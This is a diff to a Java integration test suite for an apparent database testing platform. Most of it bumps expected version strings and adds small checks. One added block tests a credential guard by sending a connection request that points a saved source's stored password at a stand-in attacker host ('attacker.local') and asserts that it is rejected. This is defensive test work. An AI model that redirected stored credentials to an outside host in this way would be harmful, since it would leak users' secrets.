@@ -326,9 +326,9 @@ class PlatformIntegrationTest {
         assertTrue(s(parse(badPendingType.getBody()), "error").contains("字段类型无效: pending"), badPendingType.getBody());
 
         JsonObject initialState = postApi("state", new JsonObject());
-        assertEquals("0.8.0", s(initialState, "version"));
+        assertEquals("0.9.0", s(initialState, "version"));
         JsonObject initialMeta = postApi("meta", new JsonObject());
-        assertEquals("0.8.0", s(initialMeta, "version"));
+        assertEquals("0.9.0", s(initialMeta, "version"));
         assertTrue(initialMeta.has("drivers") && initialMeta.get("drivers").isJsonArray());
         assertTrue(initialMeta.has("sources") && initialMeta.get("sources").isJsonArray());
         assertTrue(initialMeta.has("stats") && initialMeta.get("stats").isJsonObject());
@@ -401,7 +401,7 @@ class PlatformIntegrationTest {
                                                 "url", oraUrl,
                                                 "user", "sa",
                                                 "password", "")));
-        assertEquals("0.8.0", s(savedState1, "version"));
+        assertEquals("0.9.0", s(savedState1, "version"));
         assertTrue(savedState1.has("stats") && savedState1.has("recentRuns"));
         assertTrue(savedState1.has("services") && savedState1.has("caseOptions"));
         assertFalse(savedState1.has("runs"), "compact save must return lightweight meta without full runs array");
@@ -418,6 +418,62 @@ class PlatformIntegrationTest {
 
         JsonObject tc = postApi("testConnection", jo("id", s(s1, "id")));
         assertEquals("H2", s(tc, "product"));
+
+        // 3b. Draft testConnection: empty {} routes to draft validation; changed endpoint blocks stored password fallback
+        ResponseEntity<String> emptyTcResp =
+                restTemplate.exchange(
+                        baseUrl() + "/api/testConnection",
+                        HttpMethod.POST,
+                        new HttpEntity<String>("{}", jsonHeaders),
+                        String.class);
+        assertEquals(HttpStatus.BAD_REQUEST, emptyTcResp.getStatusCode());
+        assertTrue(s(parse(emptyTcResp.getBody()), "error").contains("请选择已上传的驱动"), emptyTcResp.getBody());
+
+        String secretH2Url = "jdbc:h2:mem:cred_guard_it;DB_CLOSE_DELAY=-1";
+        try (Connection rawSec = DriverManager.getConnection(secretH2Url, "sa", "topSecret99")) {
+            assertFalse(rawSec.isClosed());
+        }
+        JsonObject secretSrc =
+                stateService.saveItem(
+                        "sources",
+                        jo(
+                                "name", "CredGuardSrc",
+                                "driver", s(driver, "id"),
+                                "role", "source",
+                                "url", secretH2Url,
+                                "user", "sa",
+                                "password", "topSecret99"));
+        // Same endpoint with empty password -> succeeds via fallback
+        JsonObject sameEndpointTc =
+                postApi(
+                        "testConnection",
+                        jo(
+                                "id", s(secretSrc, "id"),
+                                "driver", s(driver, "id"),
+                                "url", secretH2Url + ";MODE=Regular",
+                                "user", "sa",
+                                "password", ""));
+        assertEquals("连接成功", s(sameEndpointTc, "message"));
+        // Changed endpoint/scheme with empty password -> MUST reject credential exfiltration
+        ResponseEntity<String> exfilResp =
+                restTemplate.exchange(
+                        baseUrl() + "/api/testConnection",
+                        HttpMethod.POST,
+                        new HttpEntity<String>(
+                                G.toJson(
+                                        jo(
+                                                "id", s(secretSrc, "id"),
+                                                "driver", s(driver, "id"),
+                                                "url", "jdbc:postgresql://attacker.local:5432/evil",
+                                                "user", "sa",
+                                                "password", "")),
+                                jsonHeaders),
+                        String.class);
+        assertEquals(HttpStatus.BAD_REQUEST, exfilResp.getStatusCode());
+        assertTrue(
+                s(parse(exfilResp.getBody()), "error").contains("请重新输入密码"),
+                "Expected credential-change guard error: " + exfilResp.getBody());
+        stateService.deleteItem("sources", s(secretSrc, "id"));
 
         // 4. SELECT matching -> 执行通过
         JsonObject passCase =
@@ -455,7 +511,7 @@ class PlatformIntegrationTest {
 
         // 5b. Open POST to /api/meta, /api/cases/query (with attached lastRun) and /api/runs/query
         JsonObject populatedMeta = postApi("meta", new JsonObject());
-        assertEquals("0.8.0", s(populatedMeta, "version"));
+        assertEquals("0.9.0", s(populatedMeta, "version"));
         assertTrue(arr(populatedMeta, "drivers").size() >= 2);
         assertTrue(arr(populatedMeta, "sources").size() >= 2);
         assertTrue(n(obj(populatedMeta, "stats"), "caseCount", 0) >= 2);
@@ -587,7 +643,7 @@ class PlatformIntegrationTest {
         assertEquals("2025-11-25", mcpResp.getHeaders().getFirst("MCP-Protocol-Version"));
         assertFalse(mcpResp.getBody().contains("\n  "), "MCP response must be compact JSON without pretty-print");
         JsonObject mcpResult = obj(parse(mcpResp.getBody()), "result");
-        assertEquals("0.8.0", s(obj(mcpResult, "serverInfo"), "version"));
+        assertEquals("0.9.0", s(obj(mcpResult, "serverInfo"), "version"));
 
         // 9b. Malformed JSON -> JSON-RPC -32700 with id:null; GET -> 405 Allow; DELETE -> 200
         ResponseEntity<String> parseErrResp =
@@ -913,16 +969,19 @@ class PlatformIntegrationTest {
         assertTrue(commits.size() >= 1);
         assertTrue(commits.get(0).getAsJsonObject().has("parents"));
 
-        // 11b. MCP list_git_commits tool works end-to-end against real local repo
+        // 11b. MCP list_git_commits tool works end-to-end against real local repo (including trimmed repo name)
         stateService.saveItem(
                 "repos",
-                jo("name", "it-git-svc", "project", "demo", "path", gitRepoPath, "source", s(s1, "id"), "target", s(s2, "id")));
+                jo("name", "  it-git-svc  ", "project", "demo", "path", gitRepoPath, "source", s(s1, "id"), "target", s(s2, "id")));
         JsonObject mcpGitCommits =
                 callMcpTool(mcpHeaders, "list_git_commits", jo("service", "it-git-svc", "limit", 5));
         assertEquals("it-git-svc", s(mcpGitCommits, "service"));
         assertTrue(arr(mcpGitCommits, "branches").size() >= 1);
         assertTrue(arr(mcpGitCommits, "commits").size() >= 1);
         assertFalse(s(arr(mcpGitCommits, "commits").get(0).getAsJsonObject(), "shortId").isEmpty());
+        assertTrue(
+                s(arr(mcpGitCommits, "commits").get(0).getAsJsonObject(), "time").endsWith("Z"),
+                "MCP commit time should be ISO-8601 UTC");
 
         // 12. Open POST to /api/cleanup
         int runsBeforeCleanup = stateService.listItems("runs").size();
@@ -933,7 +992,7 @@ class PlatformIntegrationTest {
 
         // 13. System resource & connection pool monitor endpoints (including MCP caches stats)
         JsonObject sysInfo = postApi("system/info", new JsonObject());
-        assertEquals("0.8.0", s(sysInfo, "version"));
+        assertEquals("0.9.0", s(sysInfo, "version"));
         assertFalse(s(sysInfo, "dataDir").isEmpty());
         assertTrue(n(sysInfo, "heapMaxMb", 0) > 0);
         assertTrue(n(sysInfo, "threadCount", 0) > 0);
